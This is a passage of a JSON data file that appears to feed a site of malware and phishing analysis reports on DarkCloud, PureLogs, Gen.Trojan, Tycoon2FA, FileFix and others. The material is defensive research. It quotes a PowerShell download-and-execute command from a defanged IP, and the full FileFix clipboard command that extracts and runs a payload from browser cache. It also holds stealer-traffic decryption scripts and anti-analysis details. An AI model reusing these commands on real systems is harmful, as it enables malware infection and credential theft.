+            "type": "paragraph",
+            "text": "The dumped file appears to be written in Visual Basic and is 32-bit, unlike the original 64-bit sample."
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "VirusTotal reported broad detection, with some vendors labeling the file as DarkCloud. I opened the dump in PE-bear to inspect its layout. The usual repair process is to align raw and virtual addresses, calculate raw sizes from adjacent section offsets, and, if necessary, match the image base to the address used for the dump."
+          },
+          {
+            "type": "paragraph",
+            "text": "In this case, the import address table did not appear to need repair. Running Strings against the dumped file exposed clear-text configuration data."
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The original dump1.bin appeared to contain two executables. After splitting them, both looked UPX-packed. Their strings remained the same, but IDA could interpret the separated files correctly."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/darkcloud.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/DarkCloud.pdf",
+    "context": "Broadcom describes DarkCloud as an information stealer commonly distributed through invoice-themed spam. Documented collection targets include credentials, browser data, documents, screenshots, and keystrokes.",
+    "contextSources": [
+      {
+        "label": "Broadcom: DarkCloud Stealer",
+        "url": "https://www.broadcom.com/support/security-center/protection-bulletin/darkcloud-stealer"
+      }
+    ]
+  },
+  {
+    "title": "PurelogStealer",
+    "slug": "purelogstealer",
+    "coverImage": "/screenshots/purelogstealer/figure-01.webp",
+    "scopeNote": "The executable below is identified as PureLogs in the original report. It is not presented as the same file or delivery chain examined by Swiss Post; that analysis provides background on the wider family.",
+    "category": "Malware analysis",
+    "summary": "PureLogs is a .NET information stealer with anti-analysis checks, credential-collection modules, and encrypted network output. This report removes .NET Reactor protection and follows its sandbox checks, application targeting, COM elevation path, compression, and AES key derivation.",
+    "pageCount": 14,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Opening the sample in dnSpy"
+          },
+          {
+            "type": "paragraph",
+            "text": "dnSpy identified .NET Reactor protection. I used .NETReactorSlayer in an attempt to remove it."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Before and after .NETReactorSlayer"
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I added the debugger windows shown below before continuing."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Mutex creation before execution"
+          },
+          {
+            "type": "paragraph",
+            "text": "smethod_7() calls the anti-analysis and anti-debugging checks, then terminates the process when their flags match. smethod_1() looks for Sandboxie through SbieCtrl and SbieDll.dll. smethod_0() reads SystemInformation.TerminalServerSession, a .NET property that reports whether the program is running in a Terminal Services or Remote Desktop session."
+          },
+          {
+            "type": "heading",
+            "text": "smethod_2(): CheckRemoteDebuggerPresent"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "smethod_5() runs a series of anti-debugging checks and terminates the application when one matches."
+          },
+          {
+            "type": "heading",
+            "text": "Anti-sandbox checks in smethod_6()"
+          },
+          {
+            "type": "paragraph",
+            "text": "The routine checks for screen resolutions associated with test systems or virtual machines, including 1280×1024, 1280×720, and 1024×768. It also flags launches from unusual locations such as the root of C: or the system temporary directory, and checks whether the executable name is unusually long."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The same routine compares the username and computer name against a hard-coded list that includes researcher- and sandbox-like names. The static-fields view also reveals several long strings and an IP address."
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I used the analyzer to trace where that value is referenced."
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The main routine checks HKEY_CURRENT_USER\\SOFTWARE\\IqswyHgVpagFHxu to determine whether the binary has run before."
+          },
+          {
+            "type": "heading",
+            "text": "Privilege escalation in Class 12, smethod_0()"
+          },
+          {
+            "type": "paragraph",
+            "text": "The routine impersonates explorer.exe."
+          }
+        ]
+      },
+      {
+        "number": 9,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The code creates new GUID objects and passes them to smethod_1() for COM elevation. The credential-collection path then checks FileZilla, Telegram, Steam, and Discord, storing any recovered data under the relevant application name. If no target yields data, the function returns null; otherwise, it consolidates the collected values into a structure for later use or exfiltration."
+          }
+        ]
+      },
+      {
+        "number": 10,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "smethod_1() extracts saved FTP credentials from FileZilla and may also capture a token with a regular expression. smethod_2() searches Discord's LevelDB storage for user tokens. Both are consistent with information-stealing behavior."
+          }
+        ]
+      },
+      {
+        "number": 11,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The Steam-related function contains the regular expression [A-Za-z0-9-_]{16,}\\.[A-Za-z0-9-_]{40,}\\.[A-Za-z0-9-_]{40,}, a three-part token pattern. Gclass4 also exposes the configuration values seen earlier, including an IP address, port, and a Test string used as the build identifier."
+          }
+        ]
+      },
+      {
+        "number": 12,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Network functionality"
+          },
+          {
+            "type": "paragraph",
+            "text": "smethod_1() writes the original length of an input byte array into a memory stream, compresses the data with GZip, appends the compressed output, and returns the combined byte array."
+          }
+        ]
+      },
+      {
+        "number": 13,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "smethod_3() prepares the key material. It converts the hard-coded string 1Z11wTrtsFc2ElgroUCsBHiSCgDJR10wV8SZ0IiP53cFzgsdKYIDGMdEHsogfICrEG6vsh to UTF-8 bytes, hashes it with SHA-512, and passes the digest to smethod_4() with the data to be encrypted."
+          },
+          {
+            "type": "paragraph",
+            "text": "smethod_4() defines a fixed 16-byte salt and uses PBKDF2 through Rfc2898DeriveBytes with 1,000 iterations to derive a key and IV. RijndaelManaged is configured for a 256-bit key, 128-bit block size, and CBC mode, then returns the encrypted byte array."
+          },
+          {
+            "type": "paragraph",
+            "text": "Together, the two methods implement AES-256-CBC with deterministic keying. Because the embedded string, salt, and iteration count are fixed, the same input produces the same output under the same parameters. Decryption mirrors the original process: hash the embedded string with SHA-512, run PBKDF2 with the same salt and 1,000 iterations, split the derived bytes into the key and IV, and decrypt the ciphertext in CBC mode. The embedded string, fixed salt, and derivation parameters are all required to reproduce that result."
+          }
+        ]
+      },
+      {
+        "number": 14,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "import hashlib\nfrom Crypto.Cipher import AES\nfrom Crypto.Protocol.KDF import PBKDF2\n\n# PureLogs Stealer sample - build test120922139213\ndef decrypt_purelogs(ciphertext: bytes) -> bytes:\n    password = \"1Z11wTrtsFc2ElgroUCsBHiSCgDJR10wV8SZ0IiP53cFzgsdKYIDGMdEHsogfICrEG6vsh\"\n    key_material = hashlib.sha512(password.encode(\"utf-8\")).digest()\n    salt = bytes([\n        0x75, 0x2D, 0x9E, 0xFD, 0xB8, 0xAC, 0x60, 0x9E,\n        0xEF, 0x7D, 0x1E, 0x46, 0x91, 0xE1, 0x03, 0xA1\n    ])\n    derived = PBKDF2(key_material, salt, dkLen=48, count=1000)\n    key, iv = derived[:32], derived[32:]\n    cipher = AES.new(key, AES.MODE_CBC, iv)\n    plaintext_padded = cipher.decrypt(ciphertext)\n    pad_len = plaintext_padded[-1]\n    return plaintext_padded[:-pad_len]\n\nif __name__ == \"__main__\":\n    encrypted_data = b\"...\"\n    decrypted = decrypt_purelogs(encrypted_data)\n    print(\"Decrypted output:\\n\", decrypted.decode(errors=\"ignore\"))"
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/purelogstealer.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/PurelogStealer.pdf",
+    "context": "Published PureLogs research describes a .NET information stealer reached through phishing and layered delivery chains. The family has used anti-analysis checks, modular collection routines, compression, and encrypted network output.",
+    "contextSources": [
+      {
+        "label": "Swiss Post Cybersecurity: PureLogs analysis",
+        "url": "https://www.swisspost-cybersecurity.ch/news/purelogs-infostealer-analysis-dont-judge-a-png-by-its-header"
+      }
+    ]
+  },
+  {
+    "title": "Gen.Trojan",
+    "slug": "gen-trojan",
+    "coverImage": "/screenshots/gen-trojan/figure-03.webp",
+    "scopeNote": "GEN Trojan is a generic detection label, so this sample is not attributed to a confirmed named family. The article reports only the delivery chain and behaviors visible in the supplied files.",
+    "category": "Malware analysis",
+    "summary": "This report follows a generic Trojan-labeled sample from a ZIP-delivered Windows shortcut into PowerShell, a downloaded executable, deceptive file staging, persistence strings, and a hard-coded host. The available evidence supports a loader or dropper role rather than a precise malware-family name.",
+    "pageCount": 8,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "Hash of executable payload: AE4C19C67AA7944D5FDE3B473EC4EA94"
+          },
+          {
+            "type": "paragraph",
+            "text": "The sample was delivered by email as a ZIP archive containing a shortcut disguised as a document. The shortcut embeds a PowerShell command that downloads and stages the next payload. It invokes PowerShell through cmd.exe with execution-policy bypass, saves a binary from a hard-coded IP address under a misleading name in the user profile, and executes it."
+          },
+          {
+            "type": "code",
+            "text": "%windir%\\System32\\cmd.exe /c powershell.exe ExecutionPolicy Bypass (New-Object System.Net.WebClient).DownloadFile('hxxp://178[.]16[.]54[.]109/spl.exe', '%userprofile%\\windrv.exe'); Start-Process '%userprofile%\\windrv.exe'"
+          },
+          {
+            "type": "paragraph",
+            "text": "Detect It Easy information for the downloaded file is shown below."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The entropy suggests minimal obfuscation and no obvious packing. Extracted strings reference user-writable directories, deceptive filenames and messages, Zone.Identifier handling, persistence through the Run registry key, and retrieval from a hard-coded IP address with browser-like User-Agent strings. Together, those observations are consistent with a Windows loader or dropper."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Other strings suggest possible political messaging. Content hosted at 178[.]16[.]54[.]109 included a Bitcoin address described as supporting donations to Ukraine. Fingerprinting services placed the host in Germany at the time checked, while urlscan.io showed that it had served several files."
+          },
+          {
+            "type": "paragraph",
+            "text": "Static analysis shows that the program displays an error through MessageBoxA, contacts its command-and-control host to download a file, and removes the Zone.Identifier stream."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": []
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The szAgent string is passed as the User-Agent when WinINet creates a session, making the HTTP traffic identify itself as Chrome on Windows 10. This may help the requests resemble ordinary browser traffic."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "This function builds a path under %APPDATA% for a file with a .jpg extension, checks whether it exists, and otherwise creates it with write access through CreateFileW. The extension appears to disguise a generic staged file rather than identify actual image content."
+          },
+          {
+            "type": "paragraph",
+            "text": "The CreateFileW arguments specify GENERIC_WRITE (0x40000000), CREATE_ALWAYS (2), and FILE_SHARE_NONE (0). Together, they create or overwrite the file for exclusive write access."
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "A flags-and-attributes value of 0 requests no special handling. The comparison with 0xFFFFFFFF checks for INVALID_HANDLE_VALUE and determines whether file creation succeeded."
+          },
+          {
+            "type": "paragraph",
+            "text": "Additional strings near the end of the binary also contain possible political references."
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": []
+      }
+    ],
+    "localPdf": "/source-pdfs/gen-trojan.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/Gen.Trojan.pdf",
+    "context": "GEN Trojan is a generic detection label rather than the name of a specific malware family. It can indicate that a file matched broad malicious characteristics, but it is not sufficient evidence for a precise family attribution.",
+    "contextSources": []
+  },
+  {
+    "title": "OnEvent evasion",
+    "slug": "onevent-evasion",
+    "coverImage": "/screenshots/onevent-evasion/figure-01.webp",
+    "scopeNote": "This article covers the specific phishing page retained in the original notes. It does not attribute the page to a named kit, operator, or externally documented campaign.",
+    "category": "Phishing analysis",
+    "summary": "This phishing-page analysis examines JavaScript that treats window resizing and execution delays as signs of inspection. Opening developer tools or pausing in a debugger can trigger a redirect before the page's real behavior is visible.",
+    "pageCount": 2,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The phishing page attaches its redirect logic to the window-resize event. Opening developer tools can trigger that path, but so can an ordinary action such as minimizing the browser, which makes the check disruptive as well as useful for evasion."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. Phishing Landing Page"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 2. Evasion Source Function"
+          },
+          {
+            "type": "paragraph",
+            "text": "The first function in the screenshot handles the redirect. It appears to rebuild commands by concatenating values from an array; the recorded expression resolves to location.href = google."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 3. Array values based on index."
+          },
+          {
+            "type": "paragraph",
+            "text": "The page also appears to use a timing check. The condition subtracts start from end and redirects when the result exceeds allow, which is set to 100. My working assumption is that stepping through the code increases that elapsed value because the system clock continues while execution is paused."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Evasion Based on Time"
+          },
+          {
+            "type": "paragraph",
+            "text": "I could change the values at a breakpoint, but the code looped and redirected me to google.com again."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/onevent-evasion.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/PhishInternals/Phish%20onEvent%20Evasion.pdf",
+    "context": "Client-side phishing pages can watch browser events and elapsed time for signs of inspection. Resizing the viewport, opening developer tools, or pausing execution may trigger a redirect before the page's intended behavior is visible.",
+    "contextSources": []
+  },
+  {
+    "title": "Dropbox phishers",
+    "slug": "dropbox-phishers",
+    "coverImage": "/screenshots/dropbox-phishers/figure-02.webp",
+    "scopeNote": "The page analyzed below is the recovered Dropbox-themed phishing page from the original notes. It is not attributed to a named service or campaign, and the observed parameters are not treated as proof of a phishing-as-a-service operation.",
+    "category": "Phishing analysis",
+    "summary": "This report examines Dropbox-themed phishing JavaScript that combines commodity obfuscation, timing and resize-based anti-analysis, and email-domain filtering. It also records the limits of what could be verified from the recovered page.",
+    "pageCount": 2,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Related reading"
+          },
+          {
+            "type": "paragraph",
+            "text": "The source notes cite Darktrace's related article, “Legitimate services, malicious intentions: getting the drop on phishing attacks abusing Dropbox,” at https://darktrace.com/blog/legitimate-services-malicious-intentions-getting-the-drop-on-phishing-attacks-abusing-dropbox."
+          },
+          {
+            "type": "paragraph",
+            "text": "The file jsnom.js was protected with JavaScript Obfuscator and could be processed with JavaScript Obfuscator Deobfuscator. The decoded snippets reuse anti-analysis functions based on timing and window-resize events. In this sample, the timing path redirects to google.com, while the resize handler did not show an effect during testing."
+          },
+          {
+            "type": "paragraph",
+            "text": "The script contains a regular expression that validates email domains and rejects free providers including Google, Yahoo, and AOL. It also excludes the specific domain mointcaremedical[.]org. Pivoting on that domain did not explain why it was singled out."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The regular expression and domain-splitting code appear to compare the submitted email domain with an email address embedded in the URL, although I did not progress far enough to verify that behavior. Other parameters contain MFA, OTP, phish, phish.id, and phish_groupid. Those names may indicate campaign or group tracking, but the notes do not establish whether the kit was sold as a service."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/dropbox-phishers.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/PhishInternals/Dropbox%20Phishers.pdf",
+    "context": "Phishing pages can use client-side obfuscation, redirect logic, and email-domain filters to control who reaches a credential form. Those checks may also make the recovered page behave differently during analysis.",
+    "contextSources": [
+      {
+        "label": "Darktrace — phishing attacks abusing Dropbox",
+        "url": "https://darktrace.com/blog/legitimate-services-malicious-intentions-getting-the-drop-on-phishing-attacks-abusing-dropbox"
+      }
+    ]
+  },
+  {
+    "title": "Agent Tesla phish",
+    "slug": "agent-tesla-phish",
+    "coverImage": "/screenshots/agent-tesla-phish/figure-07.webp",
+    "scopeNote": "The final payload in this chain is identified as consistent with Agent Tesla in the original report. It is not an exact sample documented by MITRE; MITRE is cited only for established behavior of the wider family.",
+    "category": "Phishing analysis",
+    "summary": "Agent Tesla is a .NET spyware and information-stealing family observed since at least 2014. This report reconstructs a phishing chain from linked JavaScript through obfuscated PowerShell to a final PE payload consistent with Agent Tesla.",
+    "pageCount": 5,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "This infection chain begins with a phishing email and a linked JavaScript file, then moves through ActiveX and an obfuscated PowerShell stage before reaching a PE payload consistent with Agent Tesla. The downloaded script also contains many obfuscated variables that do not appear to be referenced."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. Unused Variable Noise"
+          },
+          {
+            "type": "paragraph",
+            "text": "The script creates an ActiveXObject, builds a dictionary-like structure, and uses WScript.Shell to launch PowerShell."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 2. Dictionary"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. WScript.Shell"
+          },
+          {
+            "type": "paragraph",
+            "text": "The rest of the JavaScript repeats unused variables with apparently random values, adding noise to the file."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The PowerShell command runs an obfuscated script. In CyberChef, the Base64 decoding and null-byte removal steps produce the output shown below."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Cyberchef Decoding"
+          },
+          {
+            "type": "paragraph",
+            "text": "The decoded command still assembles its strings at runtime. I used string replacement to reconstruct the final value and retrieve the .txt file that is loaded as an assembly."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Concatenating the Strings Together"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The next figure shows the encoded text that is compiled or loaded into the assembly."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. Content of .txt File."
+          },
+          {
+            "type": "paragraph",
+            "text": "Decoding the text in CyberChef reveals an MZ header, consistent with the final Agent Tesla payload."
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 7. Compiled txt File Decoded"
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/agent-tesla-phish.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/PhishInternals/Agent%20Tesla%20Phish.pdf",
+    "context": "MITRE records Agent Tesla as .NET spyware commonly delivered through phishing. Documented capabilities include keylogging, credential theft, browser-data collection, screenshots, and several exfiltration methods.",
+    "contextSources": [
+      {
+        "label": "MITRE ATT&CK: Agent Tesla",
+        "url": "https://attack.mitre.org/software/S0331/"
+      }
+    ]
+  },
+  {
+    "title": "Tycoon2FA",
+    "slug": "tycoon2fa",
+    "coverImage": "/screenshots/tycoon2fa/figure-06.webp",
+    "scopeNote": "The recovered page is identified as Tycoon2FA in the original report. It is not claimed to be the exact page or infrastructure documented by Microsoft; that research is used only to explain the broader phishing kit.",
+    "category": "Phishing analysis",
+    "summary": "Tycoon2FA is an adversary-in-the-middle phishing-as-a-service kit built to relay sign-ins and steal authenticated session tokens, allowing account takeover even when MFA is enabled. This report focuses on decoding its client-side anti-analysis and hidden infrastructure.",
+    "pageCount": 4,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The first encoded segment belongs to the anti-analysis path. I reproduced the decoding behavior in Python using the values embedded in the HTML; in the observed examples, the shorter value served as the key."
+          },
+          {
+            "type": "code",
+            "text": "import base64\nfrom Crypto.Cipher import AES\nimport base91\n\ndata_b64 = \"\"\nkey_b64 = \"\"\nkey = base64.b64decode(key_b64)\ndata = base64.b64decode(data_b64)\niv = data[:16]\nciphertext = data[16:]\ncipher = AES.new(key, AES.MODE_CBC, iv)\ndecrypted = cipher.decrypt(ciphertext)\npadding_len = decrypted[-1]\ndecrypted = decrypted[:-padding_len]\ndecoded = base91.decode(decrypted.decode('utf-8'))\nprint(decoded.decode('utf-8'))"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The translated example is one anti-analysis function. Other checks continued to redirect the page before its initial content loaded, so I could not capture every referenced domain."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Running the decoder against another segment using the same obfuscation produced a large atob call. A later segment revealed another domain under the same .es top-level domain. It did not appear in Shodan or FOFA during the check, but Censys returned information for it."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Other observed features"
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/tycoon2fa.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/PhishInternals/Decoding%20Tycoon2FA.pdf",
+    "context": "Microsoft says Tycoon2FA emerged in 2023 and developed into a large phishing-as-a-service platform. Its redirect chain leads to a spoofed sign-in page that relays credentials and authentication in real time, then captures the resulting session token.",
+    "contextSources": [
+      {
+        "label": "Microsoft Threat Intelligence: Inside Tycoon2FA",
+        "url": "https://www.microsoft.com/en-us/security/blog/2026/03/04/inside-tycoon2fa-how-a-leading-aitm-phishing-kit-operated-at-scale/"
+      }
+    ]
+  },
+  {
+    "title": "FileFix",
+    "slug": "filefix",
+    "coverImage": "/screenshots/filefix/figure-03.webp",
+    "scopeNote": "The page analyzed below uses the FileFix technique. It is not presented as the same page or campaign described by Kaspersky; that article is cited only to explain how the technique works more broadly.",
+    "category": "Phishing analysis",
+    "summary": "FileFix is a ClickFix variation that tricks a visitor into pasting a concealed command into File Explorer's address bar. This report deobfuscates a Fortinet-themed sample and follows its clipboard command into browser-cache extraction and payload execution.",
+    "pageCount": 4,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "At the time of writing, FileFix samples could be found on FOFA with body searches targeting pages that lacked dynamic obfuscation or other preventive measures."
+          },
+          {
+            "type": "heading",
+            "text": "FOFA searches recorded in the notes"
+          },
+          {
+            "type": "code",
+            "text": "body=\"Open File Explorer and select the address bar (<strong>CTRL + L</strong>)\"\nbody=\"In the verification window, press <b>Ctrl</b>\""
+          },
+          {
+            "type": "paragraph",
+            "text": "The first query was used to locate FileFix pages. The second was recorded as a comparison query for ClickFix pages."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. FOFA results for the FileFix body search"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 2. Fortinet-themed sample page"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The FileFix JavaScript was processed by a JavaScript obfuscator. The deobfuscator used in the report was able to recover the readable flow in one pass."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. Obfuscated and deobfuscated JavaScript"
+          },
+          {
+            "type": "heading",
+            "text": "Recovered client-side flow"
+          },
+          {
+            "type": "code",
+            "text": "fetch(\"/5b900a00-71e9-45cf-acc0-d872e1d6cdaa\")\n  .then(response => response.blob())\n  .then(() => {\n    console.log(\"Image forcée en cache\");\n  });\n\nfunction pad(value) {\n  return value < 10 ? \"0\" + value : value;\n}\n\nconst now = new Date();\nconst yyyy = now.getFullYear();\nconst mm = pad(now.getMonth() + 1);\nconst dd = pad(now.getDate());\nconst h = pad(now.getHours());\nconst min = pad(now.getMinutes());\nconst sec = pad(now.getSeconds());\nconst dateString = dd + \"/\" + mm + \"/\" + yyyy + \" \" + h + \":\" + min + \":\" + sec;\ndocument.getElementById(\"dynamicTimestamp\").textContent = dateString;"
+          },
+          {
+            "type": "paragraph",
+            "text": "The first request retrieves the UUID-named resource as a blob. The French console message translates to “Image forced into cache.” The rest of this section formats the current time and writes it into the page."
+          },
+          {
+            "type": "paragraph",
+            "text": "Two click handlers then place the same command on the clipboard. The command is reproduced in full below rather than split across the PDF's two code columns."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Clipboard command"
+          },
+          {
+            "type": "code",
+            "text": "C:\\Windows\\System32\\conhost.exe --headless powershell -c \"$k='%LOCALAPPDATA%\\FortiClient\\compliance';mkdir -Force $k > $null;$d='%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Cache\\Cache_Data\\';cp $d* $k;gci $k|%{$c=[System.Text.Encoding]::Default.GetString([System.IO.File]::ReadAllBytes($_.FullName));$m=[regex]::Matches($c,'(?<=bTgQcBpv)(.*?)(?=mX6o0lBw)',16);if($m.Count-gt 0){[System.IO.File]::WriteAllBytes($k+'\\ComplianceChecker.zip',[System.Text.Encoding]::Default.GetBytes($m[0].Value));Expand-Archive $k'\\ComplianceChecker.zip' $k -Force;& $k'\\FortiClientComplianceChecker.exe'}} # \\\\Public\\Support\\VPN\\ForticlientCompliance.exe\""
+          },
+          {
+            "type": "paragraph",
+            "text": "The command starts PowerShell through headless conhost.exe and creates %LOCALAPPDATA%\\FortiClient\\compliance. It copies the contents of Chrome's Cache_Data directory into that working folder, then reads each copied file as text using the system's default encoding."
+          },
+          {
+            "type": "paragraph",
+            "text": "For every cache file, the regular expression extracts bytes between the markers bTgQcBpv and mX6o0lBw. When a match is found, those bytes are written to ComplianceChecker.zip, extracted into the same folder, and FortiClientComplianceChecker.exe is executed. The trailing \\\\Public\\Support\\VPN\\ForticlientCompliance.exe text is a benign-looking comment placed at the visible end of the copied command."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Click handlers"
+          },
+          {
+            "type": "code",
+            "text": "const path = document.getElementById(\"path\");\npath.addEventListener(\"click\", function () {\n  navigator.clipboard.writeText(command);\n});\n\nconst cFile = document.getElementById(\"conformityFile\");\ncFile.addEventListener(\"click\", function () {\n  navigator.clipboard.writeText(command);\n  conformityFile.click();\n});"
+          },
+          {
+            "type": "paragraph",
+            "text": "For readability, command in this excerpt stands for the complete clipboard value reproduced above. Both page elements copy it. The conformity-file handler also programmatically activates the file-input element after the clipboard has been populated."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/filefix.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/PhishInternals/FileFix.pdf",
+    "context": "Unlike ClickFix lures that send a victim to the Run dialog, FileFix uses the File Explorer address bar. A long clipboard value places hidden malicious code before a harmless-looking path, so the visible end of the command appears less suspicious. Kaspersky documented campaigns in which the pasted command launched PowerShell and recovered a malware archive from browser cache.",
+    "contextSources": [
+      {
+        "label": "Kaspersky: FileFix, a ClickFix variation",
+        "url": "https://www.kaspersky.com/blog/filefix-attack-windows-file-explorer/54752/"
+      }
+    ]
+  }
+]
